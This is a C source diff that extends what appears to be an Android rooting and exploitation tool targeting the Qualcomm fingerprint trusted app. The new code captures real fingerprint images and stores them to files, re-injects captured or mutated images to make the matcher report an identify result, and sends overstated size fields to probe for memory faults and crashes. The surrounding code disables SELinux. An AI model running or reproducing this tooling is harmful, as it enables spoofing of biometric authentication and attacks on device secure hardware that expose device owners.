@@ -73,6 +73,9 @@ static int g_fpc_fuzzimg;
 static int g_cpfw;
 static int g_fpc_identify;
 static int g_fpc_realgrab;
+static int g_fpc_realgrab_loop;
+static int g_fpc_seedimg;
+static int g_fpc_oversize;
 static int g_net_fd = -1;
 static const char *g_seq;
 static const char *g_go_path = "/data/local/tmp/root_go";
@@ -3830,8 +3833,15 @@ static void fpc_realgrab_probe(FILE *o)
         uint8_t cap[0x2a00];
         if (!base || blen < 0x80) goto out;
         uint32_t prev = 0;
-        int grabbed = 0;
-        for (int t = 0; t < 400; t++) {
+        int grabbed = 0, ncap = 0;
+        int maxit = g_fpc_realgrab_loop ? 2400 : 400;
+        int caps_fd = -1;
+        if (g_fpc_realgrab_loop) {
+            char cp[64];
+            snprintf(cp, sizeof(cp), "/data/local/tmp/fpc_caps_%d.bin", getpid());
+            caps_fd = open(cp, O_WRONLY | O_CREAT | O_TRUNC, 0666);
+        }
+        for (int t = 0; t < maxit; t++) {
             int rr = fpc_send_pkt(h, base, buf, fdq.fd, 6, 1, 0x2a00, NULL, 0);
             uint32_t st = ((uint32_t *)buf)[2];
             uint8_t *img = buf + 0x10;
@@ -3850,29 +3860,238 @@ static void fpc_realgrab_probe(FILE *o)
             if (t > 0 && sum != prev && nz > 0) {
                 memcpy(cap, img, 0x2a00);
                 grabbed = 1;
-                break;
+                ncap++;
+                if (caps_fd >= 0) {
+                    uint32_t hdr[4] = { 0x31435046u, (uint32_t)t, sum, nz };
+                    (void)!write(caps_fd, hdr, sizeof(hdr));
+                    (void)!write(caps_fd, cap, sizeof(cap));
+                    fsync(caps_fd);
+                }
+                int ri = fpc_send_pkt(h, base, buf, fdq.fd, 6, 4, 0x2a00, cap, 0x2a00);
+                uint32_t ist = ((uint32_t *)buf)[2];
+                int rd = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 3, 0, NULL, 0);
+                uint32_t dst = ((uint32_t *)buf)[2];
+                uint32_t d3 = ((uint32_t *)buf)[3];
+                uint32_t d4 = ((uint32_t *)buf)[4];
+                snprintf(ln, sizeof(ln),
+                         "== fgrab cap=%d t=%d reinj=%d:%08x identify=%d:%08x w3=%08x w4=%08x\n",
+                         ncap, t, ri, ist, rd, dst, d3, d4);
+                fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+                if (!g_fpc_realgrab_loop) break;
             }
             prev = sum;
             if (rr < 0 || was) break;
             usleep(250000);
         }
-        if (grabbed) {
-            int ri = fpc_send_pkt(h, base, buf, fdq.fd, 6, 4, 0x2a00, cap, 0x2a00);
-            uint32_t ist = ((uint32_t *)buf)[2];
-            int rd = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 3, 0, NULL, 0);
-            uint32_t dst = ((uint32_t *)buf)[2];
-            uint32_t d3 = ((uint32_t *)buf)[3];
-            uint32_t d4 = ((uint32_t *)buf)[4];
-            snprintf(ln, sizeof(ln),
-                     "== fgrab reinj=%d:%08x identify=%d:%08x w3=%08x w4=%08x\n",
-                     ri, ist, rd, dst, d3, d4);
-            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
-        } else {
+        if (!grabbed) {
             snprintf(ln, sizeof(ln), "== fgrab NO new capture\n");
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        } else if (g_fpc_realgrab_loop) {
+            snprintf(ln, sizeof(ln), "== fgrab loop done caps=%d\n", ncap);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        }
+        if (caps_fd >= 0) close(caps_fd);
+    }
+out:
+    if (h) QSEECom_shutdown_app(&h);
+    munmap(buf, 0x3000);
+    close(fdq.fd);
+    close(ion);
+}
+
+/* fpctzapp identify fuzz seeded with a real captured raster. Reads
+ * /data/local/tmp/fpc_seed.bin (exactly 0x2a00 bytes), applies one of
+ * several mutations and runs inject (6,4) + identify (0xb,3) so the
+ * matcher sees in-distribution ridge data. Gated by --fpc-seedimg. */
+static void fpc_seedimg_probe(FILE *o)
+{
+    char ln[256];
+    uint8_t seed[0x2a00];
+    int sf = open("/data/local/tmp/fpc_seed.bin", O_RDONLY);
+    if (sf < 0) {
+        snprintf(ln, sizeof(ln), "== seedimg no seed errno=%d\n", errno);
+        fprintf(o, "%s", ln); net_line(ln); return;
+    }
+    ssize_t got = read(sf, seed, sizeof(seed));
+    close(sf);
+    if (got != (ssize_t)sizeof(seed)) {
+        snprintf(ln, sizeof(ln), "== seedimg short seed got=%ld\n", (long)got);
+        fprintf(o, "%s", ln); net_line(ln); return;
+    }
+    int ion = open("/dev/ion", O_RDWR);
+    if (ion < 0) return;
+    struct ion_alloc_q ad;
+    memset(&ad, 0, sizeof(ad));
+    ad.len = 0x3000; ad.align = 0x1000; ad.heap_mask = 0x8000000;
+    if (ioctl(ion, ION_IOC_ALLOC_, &ad) != 0) { close(ion); return; }
+    struct ion_fd_q fdq = { ad.handle, -1 };
+    if (ioctl(ion, ION_IOC_MAP_, &fdq) != 0) { close(ion); return; }
+    uint8_t *buf = mmap(NULL, 0x3000, PROT_READ | PROT_WRITE, MAP_SHARED, fdq.fd, 0);
+    if (buf == MAP_FAILED) { close(fdq.fd); close(ion); return; }
+    struct QSEECom_handle *h = NULL;
+    int sr = QSEECom_start_app(&h, "/firmware/image", "fpctzapp", 0x80);
+    snprintf(ln, sizeof(ln), "== seedimg start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr == 0 && h) {
+        uint8_t *base = *(uint8_t **)h;
+        if (base) {
+            uint8_t img[0x2a00];
+            uint32_t rs = (uint32_t)getpid() * 2654435761u + 0x9e3779b9u;
+            int sent = 0;
+            for (int v = 0; v < 120; v++) {
+                int i, k;
+                memcpy(img, seed, sizeof(img));
+                rs ^= rs << 13; rs ^= rs >> 17; rs ^= rs << 5;
+                k = (int)(rs % 10);
+                switch (k) {
+                case 0: { /* intensity gain */
+                    int a = (int)(rs % 101) - 20;
+                    for (i = 0; i < 0x2a00; i++) {
+                        int val = seed[i] + a * ((int)seed[i] - 128) / 100;
+                        img[i] = val < 0 ? 0 : val > 255 ? 255 : (uint8_t)val;
+                    }
+                    break;
+                }
+                case 1: { /* additive noise */
+                    uint32_t n = rs | 1;
+                    for (i = 0; i < 0x2a00; i++) {
+                        n ^= n << 13; n ^= n >> 17; n ^= n << 5;
+                        int val = seed[i] + (int)(n % 33) - 16;
+                        img[i] = val < 0 ? 0 : val > 255 ? 255 : (uint8_t)val;
+                    }
+                    break;
+                }
+                case 2: { /* bit flips */
+                    int cnt = 1 + (int)(rs % 64);
+                    for (i = 0; i < cnt; i++) {
+                        rs ^= rs << 13; rs ^= rs >> 17; rs ^= rs << 5;
+                        img[rs % 0x2a00] ^= (uint8_t)(1u << (rs % 8));
+                    }
+                    break;
+                }
+                case 3: { /* wrap shift */
+                    int dx = (int)(rs % 15) - 7, dy = (int)((rs >> 8) % 15) - 7;
+                    uint8_t tmp[0x2a00];
+                    for (i = 0; i < 0x2a00; i++) {
+                        int x = (i % 56 - dx + 56) % 56;
+                        int y = (i / 56 - dy + 192) % 192;
+                        tmp[i] = seed[y * 56 + x];
+                    }
+                    memcpy(img, tmp, sizeof(img));
+                    break;
+                }
+                case 4: { /* filled rectangle */
+                    int x0 = (int)(rs % 56), y0 = (int)((rs >> 6) % 192);
+                    int w = 1 + (int)((rs >> 12) % 20), hh = 1 + (int)((rs >> 17) % 40);
+                    uint8_t fill = (rs >> 25) & 1 ? 0xff : (uint8_t)(rs >> 8);
+                    int x, y;
+                    for (y = y0; y < y0 + hh && y < 192; y++)
+                        for (x = x0; x < x0 + w && x < 56; x++)
+                            img[y * 56 + x] = fill;
+                    break;
+                }
+                case 5: /* invert */
+                    for (i = 0; i < 0x2a00; i++) img[i] = (uint8_t)(255 - seed[i]);
+                    break;
+                case 6: { /* threshold */
+                    uint8_t t = (uint8_t)rs;
+                    for (i = 0; i < 0x2a00; i++) img[i] = seed[i] > t ? 255 : 0;
+                    break;
+                }
+                case 7: { /* truncate payload */
+                    size_t off = rs % 0x2a00;
+                    memset(img + off, 0, sizeof(img) - off);
+                    break;
+                }
+                case 8: { /* swap rows */
+                    int a = (int)(rs % 192), b = (int)((rs >> 8) % 192);
+                    uint8_t tmp[56];
+                    memcpy(tmp, img + a * 56, 56);
+                    memcpy(img + a * 56, img + b * 56, 56);
+                    memcpy(img + b * 56, tmp, 56);
+                    break;
+                }
+                default: { /* random band */
+                    int y0 = (int)(rs % 192), hh = 1 + (int)((rs >> 8) % 24);
+                    uint32_t n = rs | 1;
+                    int y, x;
+                    for (y = y0; y < y0 + hh && y < 192; y++)
+                        for (x = 0; x < 56; x++) {
+                            n ^= n << 13; n ^= n >> 17; n ^= n << 5;
+                            img[y * 56 + x] = (uint8_t)n;
+                        }
+                    break;
+                }
+                }
+                int ri = fpc_send_pkt(h, base, buf, fdq.fd, 6, 4, 0x2a00, img, 0x2a00);
+                uint32_t ist = ((uint32_t *)buf)[2];
+                int rd = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 3, 0, NULL, 0);
+                uint32_t dst = ((uint32_t *)buf)[2];
+                uint32_t d3 = ((uint32_t *)buf)[3];
+                uint32_t d4 = ((uint32_t *)buf)[4];
+                int was = send_alarmed;
+                snprintf(ln, sizeof(ln),
+                         "== seedimg v=%d k=%d inj=%d:%08x id=%d:%08x w3=%08x w4=%08x\n",
+                         v, k, ri, ist, rd, dst, d3, d4);
+                fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+                sent++;
+                if (ri < 0 || was) break;
+            }
+            snprintf(ln, sizeof(ln), "== seedimg done n=%d\n", sent);
             fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
         }
     }
-out:
+    if (h) QSEECom_shutdown_app(&h);
+    munmap(buf, 0x3000);
+    close(fdq.fd);
+    close(ion);
+}
+
+/* Probe the declared-length trust: inject (6,4) with the real 0x2a00
+ * payload but an overstated size field, then check liveness/identify.
+ * Gated by --fpc-oversize. A TA crash here is a recoverable DoS. */
+static void fpc_oversize_probe(FILE *o)
+{
+    char ln[256];
+    static const uint32_t sizes[] = {
+        0x2a00, 0x2a04, 0x2b00, 0x3000, 0x4000, 0x8000,
+        0x10000, 0x100000, 0xffffffffu
+    };
+    int ion = open("/dev/ion", O_RDWR);
+    if (ion < 0) return;
+    struct ion_alloc_q ad;
+    memset(&ad, 0, sizeof(ad));
+    ad.len = 0x3000; ad.align = 0x1000; ad.heap_mask = 0x8000000;
+    if (ioctl(ion, ION_IOC_ALLOC_, &ad) != 0) { close(ion); return; }
+    struct ion_fd_q fdq = { ad.handle, -1 };
+    if (ioctl(ion, ION_IOC_MAP_, &fdq) != 0) { close(ion); return; }
+    uint8_t *buf = mmap(NULL, 0x3000, PROT_READ | PROT_WRITE, MAP_SHARED, fdq.fd, 0);
+    if (buf == MAP_FAILED) { close(fdq.fd); close(ion); return; }
+    struct QSEECom_handle *h = NULL;
+    int sr = QSEECom_start_app(&h, "/firmware/image", "fpctzapp", 0x80);
+    snprintf(ln, sizeof(ln), "== oversize start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr == 0 && h) {
+        uint8_t *base = *(uint8_t **)h;
+        if (base) {
+            uint8_t img[0x2a00];
+            memset(img, 0x5a, sizeof(img));
+            for (size_t i = 0; i < sizeof(sizes) / sizeof(sizes[0]); i++) {
+                int ri = fpc_send_pkt(h, base, buf, fdq.fd, 6, 4, sizes[i], img, 0x2a00);
+                uint32_t ist = ((uint32_t *)buf)[2];
+                int rd = fpc_send_pkt(h, base, buf, fdq.fd, 0xb, 3, 0, NULL, 0);
+                uint32_t dst = ((uint32_t *)buf)[2];
+                uint32_t d3 = ((uint32_t *)buf)[3];
+                uint32_t d4 = ((uint32_t *)buf)[4];
+                int was = send_alarmed;
+                snprintf(ln, sizeof(ln),
+                         "== oversize sz=%08x inj=%d:%08x id=%d:%08x w3=%08x w4=%08x\n",
+                         sizes[i], ri, ist, rd, dst, d3, d4);
+                fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+                if (ri < 0 || rd < 0 || was) break;
+            }
+        }
+    }
     if (h) QSEECom_shutdown_app(&h);
     munmap(buf, 0x3000);
     close(fdq.fd);
@@ -4468,6 +4687,9 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--cpfw")) g_cpfw = 1;
         else if (!strcmp(argv[i], "--fpc-identify")) g_fpc_identify = 1;
         else if (!strcmp(argv[i], "--fpc-realgrab")) g_fpc_realgrab = 1;
+        else if (!strcmp(argv[i], "--fpc-realgrab-loop")) g_fpc_realgrab_loop = 1;
+        else if (!strcmp(argv[i], "--fpc-seedimg")) g_fpc_seedimg = 1;
+        else if (!strcmp(argv[i], "--fpc-oversize")) g_fpc_oversize = 1;
         else if (!strcmp(argv[i], "--tries") && i + 1 < argc) g_tries = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hog-mb") && i + 1 < argc) hog_mb = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--seq") && i + 1 < argc) g_seq = argv[++i];
@@ -4560,14 +4782,43 @@ int main(int argc, char **argv) {
     setenforce0();
 
     /* fpctzapp real-image grab + identify match test. */
-    if (g_fpc_realgrab) {
+    if (g_fpc_realgrab || g_fpc_realgrab_loop) {
         char fp[64];
         snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_enr_%d.txt", getpid());
         FILE *fo = fopen(fp, "w");
         if (!fo) return 1;
         setvbuf(fo, NULL, _IONBF, 0);
-        fprintf(fo, "== fpc-realgrab uid=%d pid=%d\n", getuid(), getpid());
+        fprintf(fo, "== fpc-realgrab%s uid=%d pid=%d\n",
+                g_fpc_realgrab_loop ? "-loop" : "", getuid(), getpid());
         fpc_realgrab_probe(fo);
+        fclose(fo);
+        sync();
+        return 0;
+    }
+
+    /* fpctzapp seeded identify fuzz (real captured raster seed). */
+    if (g_fpc_seedimg) {
+        char fp[64];
+        snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_inj_%d.txt", getpid());
+        FILE *fo = fopen(fp, "w");
+        if (!fo) return 1;
+        setvbuf(fo, NULL, _IONBF, 0);
+        fprintf(fo, "== fpc-seedimg uid=%d pid=%d\n", getuid(), getpid());
+        fpc_seedimg_probe(fo);
+        fclose(fo);
+        sync();
+        return 0;
+    }
+
+    /* fpctzapp declared-length trust probe. */
+    if (g_fpc_oversize) {
+        char fp[64];
+        snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_inj_%d.txt", getpid());
+        FILE *fo = fopen(fp, "w");
+        if (!fo) return 1;
+        setvbuf(fo, NULL, _IONBF, 0);
+        fprintf(fo, "== fpc-oversize uid=%d pid=%d\n", getuid(), getpid());
+        fpc_oversize_probe(fo);
         fclose(fo);
         sync();
         return 0;
